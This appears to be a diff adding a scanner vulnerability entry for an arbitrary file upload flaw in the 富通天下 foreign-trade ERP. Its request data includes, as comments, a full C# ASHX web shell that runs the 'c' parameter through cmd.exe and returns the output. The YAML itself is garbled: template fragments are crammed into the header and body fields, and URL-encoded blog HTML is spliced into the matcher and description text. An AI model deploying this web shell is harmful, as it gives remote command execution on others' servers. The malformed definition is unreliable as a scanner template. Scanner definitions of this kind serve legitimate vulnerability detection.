@@ -1,0 +1,139 @@
+Id:
+VulnIde: 'vuln-Tss-4928'
+Name: '富通天下-外贸ERP-UploadEmailAttr-任意文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/JoinfWebFile/temp/emailatta/{{path}}.ashx'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/119.0
+      extractors: 
+    PostData: |-
+      - type: regex
+      name: path
+      group: 1
+      regex:
+      - 'emailatta/(\w*/\w*)'
+      internal: true
+      matchers:
+      - type: dsl
+      dsl:
+      - status_code==200 && contains_all(body,"Hello World!")%3C/pre%3E%3Ch2 data-lake-id="nX6mW" id="nX6mW"%3E%3Cspan data-lake-id="u843f88a8" id="u843f88a8"%3E0x06 修复建议 %3C/span%3E%3C/h2%3E%3Ccard type="block" name="hr" value="data:{"id":"blgk3"}"%3E%3C/card%3E%3Cp data-lake-id="u23bd8d68" id="u23bd8d68"%3E%3Cspan data-lake-id="u7b069fad" id="u7b069fad"%3E验证上传文件的类型和大小、安全处理文件名、存储位置和权限设置、对上传文件进行安全扫描、输入验证、CSRF保护、安全域设置、定期清理和日志记录。通过综合采取这些措施，可以有效地防止恶意文件上传导致的安全风险，确保用户上传的文件不会对系统造成任何损害，并维护系统的安全性和稳定性。%3C/span%3E%3C/p%3E%3Ccard type="block" name="hr" value="data:{"id":"KOQN0"}"%3E%3C/card%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: ft-erp-UploadEmailAttr-fileupload
+      info:
+      name: 富通天下-外贸ERP-UploadEmailAttr-任意文件上传
+      author: rain
+      severity: critical
+      metadata:
+      fofa: title="用户登录_富通天下外贸ERP"
+      requests:
+      - raw:
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/JoinfWebFile/temp/emailatta/{{filepath}}'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/117.0.0.0.60dabdd3d70bcd96
+      extractors: 
+    PostData: |-
+      - type: regex
+      part: body
+      name: filepath
+      regex:
+      - '/\d+\/[0-9a-zA-Z]+\.ashx'
+      internal: true
+      matchers-condition: and
+      matchers:
+      - type: dsl
+      dsl:
+      - 'contains(body_2, "12321")'
+      # 链接 ?c=whoami
+      # <%@ WebHandler Language="C#" Class="Handler2" %>
+      # using System;
+      # using System.Collections.Generic;
+      # using System.Diagnostics;
+      # using System.Web;
+      # public class Handler2 : IHttpHandler {
+      # public void ProcessRequest(HttpContext context) {
+      # string x = context.Request["c"];
+      # using (Process prc = new Process()) {
+      # prc.StartInfo.FileName = "cmd.exe";
+      # prc.StartInfo.UseShellExecute = false;
+      # prc.StartInfo.RedirectStandardInput = true;
+      # prc.StartInfo.RedirectStandardOutput = true;
+      # prc.StartInfo.RedirectStandardError = true;
+      # prc.StartInfo.CreateNoWindow = false;
+      # prc.Start();
+      # prc.StandardInput.WriteLine(x);
+      # prc.StandardInput.Close();
+      # context.Response.Write(prc.StandardOutput.ReadToEnd());
+      # context.Response.End();
+      # }
+      # }
+      # public bool IsReusable {
+      # get {
+      # return false;
+      # }
+      # }
+      # }%3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】富通天下-外贸ERP-UploadEmailAttr-任意文件上传
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ccard type="block" name="hr" value="data:{"id":"wAsZP"}"%3E%3C/card%3E%3Ch2 data-lake-id="Vr18d" id="Vr18d"%3E%3Cspan data-lake-id="u629febd3" id="u629febd3"%3E免责声明%3C/span%3E%3C/h2%3E%3Ccard type="block" name="hr" value="data:{"id":"ihbre"}"%3E%3C/card%3E%3Cp data-lake-id="u6a1d4bd5" id="u6a1d4bd5"%3E%3Cstrong%3E%3Cspan data-lake-id="u7d113ca8" id="u7d113ca8" style="color: #fe2c24"%3E此内容仅供技术交流与学习，请勿用于未经授权的场景。请遵循相关法律与道德规范。任何因使用本文所述技术而引发的法律责任，与本文作者及发布平台无关。如有内容争议或侵权，请及时私信我们！%3C/span%3E%3C/strong%3E%3C/p%3E%3Ccard type="block" name="hr" value="data:{"id":"rtaVE"}"%3E%3C/card%3E%3Ch2 data-lake-id="QcKFd" id="QcKFd"%3E%3Cspan data-lake-id="uf4402a9e" id="uf4402a9e"%3E0x01 产品简介%3C/span%3E%3C/h2%3E%3Ccard type="block" name="hr" value="data:{"id":"yElPP"}"%3E%3C/card%3E%3Cp data-lake-id="u9a6c21fa" id="u9a6c21fa"%3E%3Cspan data-lake-id="ubfd5fa33" id="ubfd5fa33" class="lake-fontsize-11" style="color: rgb(51, 51, 51)"%3E 富通天下外贸ERP是一款专为外贸行业量身定制的企业资源计划（ERP）软件。它涵盖了采购、销售、库存管理、财务会计等多个方面，帮助企业
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-6250）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106250
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 富通天下-外贸ERP-UploadEmailAttr-任意文件上传
+    Description: |
+      【语料描述】富通天下-外贸ERP-UploadEmailAttr-任意文件上传
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ccard type="block" name="hr" value="data:{"id":"wAsZP"}"%3E%3C/card%3E%3Ch2 data-lake-id="Vr18d" id="Vr18d"%3E%3Cspan data-lake-id="u629febd3" id="u629febd3"%3E免责声明%3C/span%3E%3C/h2%3E%3Ccard type="block" name="hr" value="data:{"id":"ihbre"}"%3E%3C/card%3E%3Cp data-lake-id="u6a1d4bd5" id="u6a1d4bd5"%3E%3Cstrong%3E%3Cspan data-lake-id="u7d113ca8" id="u7d113ca8" style="color: #fe2c24"%3E此内容仅供技术交流与学习，请勿用于未经授权的场景。请遵循相关法律与道德规范。任何因使用本文所述技术而引发的法律责任，与本文作者及发布平台无关。如有内容争议或侵权，请及时私信我们！%3C/span%3E%3C/strong%3E%3C/p%3E%3Ccard type="block" name="hr" value="data:{"id":"rtaVE"}"%3E%3C/card%3E%3Ch2 data-lake-id="QcKFd" id="QcKFd"%3E%3Cspan data-lake-id="uf4402a9e" id="uf4402a9e"%3E0x01 产品简介%3C/span%3E%3C/h2%3E%3Ccard type="block" name="hr" value="data:{"id":"yElPP"}"%3E%3C/card%3E%3Cp data-lake-id="u9a6c21fa" id="u9a6c21fa"%3E%3Cspan data-lake-id="ubfd5fa33" id="ubfd5fa33" class="lake-fontsize-11" style="color: rgb(51, 51, 51)"%3E 富通天下外贸ERP是一款专为外贸行业量身定制的企业资源计划（ERP）软件。它涵盖了采购、销售、库存管理、财务会计等多个方面，帮助企业
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-6250）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-6250)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-6250). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
